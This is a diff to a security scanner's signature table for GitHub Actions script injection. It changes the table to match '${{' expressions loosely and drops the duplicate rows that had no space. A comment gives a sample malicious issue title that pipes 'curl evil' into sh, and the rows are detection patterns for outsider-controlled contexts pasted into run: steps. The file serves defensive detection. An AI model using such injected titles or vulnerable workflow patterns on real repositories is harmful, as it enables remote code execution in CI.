@@ -3,7 +3,8 @@
 # kind is a planner sink kind: sql, nosql, shell, code_eval, deserialize,
 # file, http_client or template. A signature is a plain byte
 # string of 2 to 64 bytes, matched case-sensitively on each line of the
-# redacted file, comments and strings included. A signature that starts
+# redacted file, comments and strings included; only expression rows
+# (starting "${{", see the CI section) fold case and skip blanks. A signature that starts
 # with an identifier byte (A-Z, a-z, 0-9, _) must not follow one, so
 # "open(" does not match "fopen(". A signature ending in "(" after an
 # identifier byte also matches with spaces or tabs before the "(", so
@@ -348,13 +349,16 @@ sql	execSQL(	db.execSQL(sql);
 # whose value an outsider writes (an issue, pull request, comment,
 # review, discussion, commit or branch name) is pasted into the step's
 # script text before the shell runs, so a title such as
-# `"; curl evil | sh #` runs as a command. Each context has a row
-# with and without one blank after "${{". The match is exact, so it
-# misses two or more blanks, a tab or a line break after "${{", another
-# letter case (Actions reads names case-insensitively), index syntax
-# (github.event['issue']['title']) and a context inside another
-# function such as join(github.event.commits.*.message) or format(...);
-# those rest on discovery (#585). Lines outside a script also hit: the env: or
+# `"; curl evil | sh #` runs as a command. A row starting with "${{" is
+# an expression row (#585, ADR 0017 amendment): its rest is lowercase
+# names joined by "."; it matches "${{", then any spaces, tabs or line
+# breaks, then the names in any ASCII letter case, each after the first
+# written ".name" or "['name']" (the last name is a prefix, so its "']"
+# is not needed), as the Actions evaluator reads them. Still missed, left
+# to discovery: blanks around "." or inside "[ ]", a non-ASCII index
+# string, and a context that is not first in the expression (after an
+# operator or parenthesis, or wrapped: join(...), format(...)). The toJSON rows
+# below are exact. Lines outside a script also hit: the env: or
 # with: line that moves such a value into a variable or an action input
 # (only its "$VAR" use is safe, and that line does not hit), a
 # concurrency group:, cache key: or run-name: holding github.head_ref,
@@ -368,51 +372,28 @@ sql	execSQL(	db.execSQL(sql);
 # $CI_MERGE_REQUEST_TITLE and $CI_COMMIT_MESSAGE are environment
 # variables the shell expands at run time, never pasted into the script.
 shell	${{ github.event.issue.title	run: echo "${{ github.event.issue.title }}"
-shell	${{github.event.issue.title	run: echo "${{github.event.issue.title }}"
 shell	${{ github.event.issue.body	run: echo "${{ github.event.issue.body }}"
-shell	${{github.event.issue.body	run: echo "${{github.event.issue.body }}"
 shell	${{ github.event.pull_request.title	run: echo "${{ github.event.pull_request.title }}"
-shell	${{github.event.pull_request.title	run: echo "${{github.event.pull_request.title }}"
 shell	${{ github.event.pull_request.body	run: echo "${{ github.event.pull_request.body }}"
-shell	${{github.event.pull_request.body	run: echo "${{github.event.pull_request.body }}"
 shell	${{ github.event.pull_request.head.ref	run: git checkout "${{ github.event.pull_request.head.ref }}"
-shell	${{github.event.pull_request.head.ref	run: git checkout "${{github.event.pull_request.head.ref }}"
 shell	${{ github.event.pull_request.head.label	run: echo "${{ github.event.pull_request.head.label }}"
-shell	${{github.event.pull_request.head.label	run: echo "${{github.event.pull_request.head.label }}"
 shell	${{ github.event.pull_request.head.repo.default_branch	run: echo ${{ github.event.pull_request.head.repo.default_branch }}
-shell	${{github.event.pull_request.head.repo.default_branch	run: echo ${{github.event.pull_request.head.repo.default_branch }}
 shell	${{ github.event.comment.body	run: echo "${{ github.event.comment.body }}"
-shell	${{github.event.comment.body	run: echo "${{github.event.comment.body }}"
 shell	${{ github.event.review.body	run: echo "${{ github.event.review.body }}"
-shell	${{github.event.review.body	run: echo "${{github.event.review.body }}"
 shell	${{ github.event.review_comment.body	run: echo "${{ github.event.review_comment.body }}"
-shell	${{github.event.review_comment.body	run: echo "${{github.event.review_comment.body }}"
 shell	${{ github.event.discussion.title	run: echo "${{ github.event.discussion.title }}"
-shell	${{github.event.discussion.title	run: echo "${{github.event.discussion.title }}"
 shell	${{ github.event.discussion.body	run: echo "${{ github.event.discussion.body }}"
-shell	${{github.event.discussion.body	run: echo "${{github.event.discussion.body }}"
 shell	${{ github.event.head_commit.message	run: echo "${{ github.event.head_commit.message }}"
-shell	${{github.event.head_commit.message	run: echo "${{github.event.head_commit.message }}"
 shell	${{ github.event.head_commit.author.	run: echo "${{ github.event.head_commit.author.name }}"
-shell	${{github.event.head_commit.author.	run: echo "${{github.event.head_commit.author.name }}"
 shell	${{ github.event.commits	run: echo "${{ github.event.commits[0].message }}"
-shell	${{github.event.commits	run: echo "${{github.event.commits[0].message }}"
 shell	${{ github.event.pages	run: echo "${{ github.event.pages[0].page_name }}"
-shell	${{github.event.pages	run: echo "${{github.event.pages[0].page_name }}"
 shell	${{ github.event.workflow_run.head_branch	run: echo "${{ github.event.workflow_run.head_branch }}"
-shell	${{github.event.workflow_run.head_branch	run: echo "${{github.event.workflow_run.head_branch }}"
 shell	${{ github.event.workflow_run.head_commit.	run: echo "${{ github.event.workflow_run.head_commit.message }}"
-shell	${{github.event.workflow_run.head_commit.	run: echo "${{github.event.workflow_run.head_commit.message }}"
 shell	${{ github.head_ref	run: git push origin "${{ github.head_ref }}"
-shell	${{github.head_ref	run: git push origin "${{github.head_ref }}"
 shell	${{ github.event.workflow_run.display_title	run: echo "${{ github.event.workflow_run.display_title }}"
-shell	${{github.event.workflow_run.display_title	run: echo "${{github.event.workflow_run.display_title }}"
 shell	${{ github.event.workflow_run.pull_requests	run: echo "${{ github.event.workflow_run.pull_requests[0].head.ref }}"
-shell	${{github.event.workflow_run.pull_requests	run: echo "${{github.event.workflow_run.pull_requests[0].head.ref }}"
 shell	${{ github.event.merge_group.head_commit.message	run: echo "${{ github.event.merge_group.head_commit.message }}"
-shell	${{github.event.merge_group.head_commit.message	run: echo "${{github.event.merge_group.head_commit.message }}"
 shell	${{ github.event.check_suite.head_branch	run: git checkout "${{ github.event.check_suite.head_branch }}"
-shell	${{github.event.check_suite.head_branch	run: git checkout "${{github.event.check_suite.head_branch }}"
 shell	toJSON(github)	run: echo '${{ toJSON(github) }}'
 shell	toJson(github)	run: echo '${{ toJson(github) }}'
 shell	toJSON(github.event)	run: echo '${{ toJSON(github.event) }}'
